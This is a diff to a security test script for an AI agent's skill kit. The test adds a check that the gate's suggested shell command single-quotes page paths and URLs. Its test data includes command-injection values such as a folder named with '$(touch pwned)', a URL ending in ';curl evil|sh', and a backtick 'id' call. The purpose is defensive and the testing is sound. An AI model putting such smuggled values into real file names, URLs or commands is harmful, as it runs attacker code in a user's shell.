@@ -12,6 +12,7 @@
 //      scripts/lib/net.mjs fetches from a host SECURITY.md does not list (and the other way round), or a network API
 //      (fetch, http.get, WebSocket, node:net) is used outside scripts/lib/net.mjs;
 //   5. a child process is started outside scripts/lib/proc.mjs, or proc.mjs starts node on a file outside the skill;
+//      or the command the gate tells the agent to run holds a page, URL or root a shell would expand;
 //   6. eval or new Function appears;
 //      or the kit's runtime sets HTML from text it read from the page (textContent into innerHTML);
 //   7. the Stop hook does more than exit with no build armed (it must write nothing, block nothing, and leave a linked
@@ -177,6 +178,12 @@ const NAMED = hostsIn(section('### Hosts that are only named'));
   check(refused, 'proc.mjs refuses to run a script outside the skill');
   const gate = read(path.join(SKILL, 'scripts', 'gate.mjs'));
   check(!/armingGate|TASTE_SKILL_GATE_HANDOFF|\bm\.gate\s*[^=]|marker\.gate|\.gate\)/.test(gate.replace(/delete m\.gate/g, '')), 'gate.mjs never runs a gate.mjs a project file names');
+  // v2.5.5 security 5: the polish step's command (the hook's block tells the agent to run it) held the page path in
+  // double quotes and a build.json url bare: a project folder named $(...) or a url with ; ran in the agent's shell
+  const sw = /const shellWord = (s => [^\n]+);/.exec(gate)?.[1];
+  let shellWord = null; try { if (sw) shellWord = (await import('data:text/javascript,' + encodeURIComponent('export default ' + sw))).default; } catch { /* none */ }
+  const words = [['index.html', '"index.html"'], ['site/x y/index.html', "'site/x y/index.html'"], ['x/$(touch pwned)/index.html', "'x/$(touch pwned)/index.html'"], ['http://localhost:5173/;curl evil|sh', "'http://localhost:5173/;curl evil|sh'"], ['a`id`', "'a`id`'"], ["it's/index.html", null]];
+  check(!!shellWord && words.every(([w, want]) => shellWord(w) === want) && /const run = words\.includes\(null\)/.test(gate) && !/`"\$\{page\}"`/.test(gate), 'the command the gate tells the agent to run holds the page, url and root as single-quoted words (no $( ), backtick or ; from a project runs)');
   const hook = read(path.join(SKILL, 'SKILL.md')).match(/command: '([^\n]*)'/)?.[1] || '';
   check(hook.indexOf('$HOME/.claude/skills') > 0 && hook.indexOf('$HOME/.claude/skills') < hook.indexOf('$CLAUDE_PROJECT_DIR/') && !/>\s*\.taste-skill/.test(hook), 'the Stop hook looks in the skill\'s install places before the project\'s own copy, and writes no file');
 }
